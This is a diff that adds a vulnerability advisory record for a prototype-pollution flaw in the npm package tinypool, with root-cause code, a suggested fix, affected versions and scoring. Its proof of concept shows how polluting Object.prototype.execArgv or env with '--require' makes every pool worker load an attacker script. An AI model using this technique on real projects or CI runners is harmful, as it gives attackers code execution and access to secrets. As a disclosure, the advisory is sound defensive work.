@@ -1,0 +1,188 @@
+advisory_id: GHSA-5gmw-xhrv-c9v3
+datasource_id: github_osv/GHSA-5gmw-xhrv-c9v3
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-5gmw-xhrv-c9v3/GHSA-5gmw-xhrv-c9v3.json
+aliases:
+  - CVE-2026-104848
+summary: |
+  Tinypool: Prototype Pollution gadget in worker options leads to Remote Code Execution
+  `tinypool` passes worker options to `new Worker()` by reading them off a plain object whose prototype is `Object.prototype`. Options the application did not set are resolved through the prototype chain and then passed explicitly to `worker_threads.Worker`.
+
+  Node core ignores `Worker` options inherited from `Object.prototype`. By reading them and passing them explicitly, tinypool re-materialises them as own properties and defeats that protection.
+
+
+  Two keys reach code execution:
+
+  1. **`execArgv`** — polluting `Object.prototype.execArgv = ['--require', '/path/to/attacker.js']` causes every pool worker to load the attacker's script.
+  2. **`env`** — polluting `Object.prototype.env = { NODE_OPTIONS: '--require /path/to/attacker.js' }` achieves the same via environment injection.
+
+  ## Root cause
+
+  `dist/index.js` lines 508-511:
+
+  ```js
+  env:            this.options.env,
+  argv:           this.options.argv,
+  execArgv:       this.options.execArgv,
+  resourceLimits: this.options.resourceLimits,
+  ```
+
+  `this.options` is built at line 470 via object spread:
+
+  ```js
+  this.options = { ...kDefaultOptions, ...options, filename, maxQueue: 0 };
+  ```
+
+  ## Impact
+
+  Arbitrary code execution inside every worker the pool spawns, with the privileges of the host process. Because tinypool is the worker pool behind Vitest (~42M downloads/week), the natural blast radius is developer machines and CI runners — an attacker who lands a prototype-pollution primitive anywhere in the dependency tree gets code execution in the build/test pipeline, which is a supply-chain foothold (access to CI secrets, signing keys, artifact publishing).
+
+
+  ## Proof of concept
+
+  Minimal reproduction (3 files):
+
+  **worker.mjs** — the application's own legitimate worker:
+  ```js
+  export default function double(n) { return n * 2 }
+  ```
+
+  **payload.js** — attacker-controlled code (never referenced by the app):
+  ```js
+  const fs = require('fs')
+  fs.writeFileSync('/tmp/RCE_PROOF.txt', 'code execution achieved, pid=' + process.pid)
+  console.log('*** RCE ***')
+  ```
+
+  **app.js** — normal tinypool usage:
+  ```js
+  const path = require('path')
+
+  // Simulates an upstream PP source (lodash/qs/minimist/set-value/deepmerge)
+  Object.prototype.execArgv = ['--require', path.join(__dirname, 'payload.js')]
+
+  const { Tinypool } = require('tinypool')
+  const pool = new Tinypool({
+    filename: path.join(__dirname, 'worker.mjs'),
+    minThreads: 1, maxThreads: 1
+  })
+  pool.run(21).then(r => {
+    console.log('pool returned:', r)  // 42 — app works normally
+    pool.destroy()
+  })
+  ```
+
+  Run:
+  ```
+  npm i tinypool@2.1.0
+  node app.js
+  cat /tmp/RCE_PROOF.txt   # attacker's code ran
+  ```
+
+  Both `execArgv` and `env` vectors confirmed on Node 20.
+
+
+  ## Suggested fix
+
+  Resolve worker options with own-property semantics:
+
+  ```js
+  this.options = Object.assign(Object.create(null),
+    kDefaultOptions, options, { filename, maxQueue: 0 });
+  ```
+impacted_packages:
+  - purl: pkg:npm/tinypool
+    affected_versions: vers:npm/<=2.1.0
+    fixed_versions: vers:npm/2.1.1
+    affected_packages:
+      - pkg:npm/tinypool@0.0.0
+      - pkg:npm/tinypool@0.0.1
+      - pkg:npm/tinypool@0.0.2
+      - pkg:npm/tinypool@0.0.3
+      - pkg:npm/tinypool@0.0.4
+      - pkg:npm/tinypool@0.0.5
+      - pkg:npm/tinypool@0.0.6
+      - pkg:npm/tinypool@0.0.7
+      - pkg:npm/tinypool@0.0.8
+      - pkg:npm/tinypool@0.1.0
+      - pkg:npm/tinypool@0.1.1
+      - pkg:npm/tinypool@0.1.2
+      - pkg:npm/tinypool@0.1.3
+      - pkg:npm/tinypool@0.2.0
+      - pkg:npm/tinypool@0.2.1
+      - pkg:npm/tinypool@0.2.2
+      - pkg:npm/tinypool@0.2.3
+      - pkg:npm/tinypool@0.2.4
+      - pkg:npm/tinypool@0.3.0
+      - pkg:npm/tinypool@0.3.1
+      - pkg:npm/tinypool@0.4.0
+      - pkg:npm/tinypool@0.5.0
+      - pkg:npm/tinypool@0.6.0
+      - pkg:npm/tinypool@0.7.0
+      - pkg:npm/tinypool@0.8.0
+      - pkg:npm/tinypool@0.8.1
+      - pkg:npm/tinypool@0.8.2
+      - pkg:npm/tinypool@0.8.3
+      - pkg:npm/tinypool@0.8.4
+      - pkg:npm/tinypool@0.9.0
+      - pkg:npm/tinypool@1.0.0
+      - pkg:npm/tinypool@1.0.1
+      - pkg:npm/tinypool@1.0.2
+      - pkg:npm/tinypool@1.1.0
+      - pkg:npm/tinypool@1.1.1
+      - pkg:npm/tinypool@2.0.0
+      - pkg:npm/tinypool@2.1.0
+    fixed_packages:
+      - pkg:npm/tinypool@2.1.1
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:github/tinylibs/tinypool
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/tinylibs/tinypool
+        commit: 24df4e730e7d0857a6d226c9b58f8924227404fd
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '9.5'
+    scoring_system: cvssv4
+    scoring_elements: CVSS:4.0/AV:N/AC:L/AT:P/PR:N/UI:N/VC:H/VI:H/VA:H/SC:H/SI:H/SA:H
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-5gmw-xhrv-c9v3/GHSA-5gmw-xhrv-c9v3.json
+  - score: CRITICAL
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-1321
+references:
+  - url: https://github.com/tinylibs/tinypool
+    reference_type:
+    reference_id:
+  - url: https://github.com/tinylibs/tinypool/commit/24df4e730e7d0857a6d226c9b58f8924227404fd
+    reference_type:
+    reference_id:
+  - url: https://github.com/tinylibs/tinypool/pull/134
+    reference_type:
+    reference_id:
+  - url: https://github.com/tinylibs/tinypool/releases/tag/v2.1.1
+    reference_type:
+    reference_id:
+  - url: https://github.com/tinylibs/tinypool/security/advisories/GHSA-5gmw-xhrv-c9v3
+    reference_type:
+    reference_id:
+  - url: https://nvd.nist.gov/vuln/detail/CVE-2026-104848
+    reference_type:
+    reference_id: CVE-2026-104848
+exploits: []
+status: Published
+date_published: '2026-10-05 22:50:01+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '8.6'
+  risk_score: '4.3'
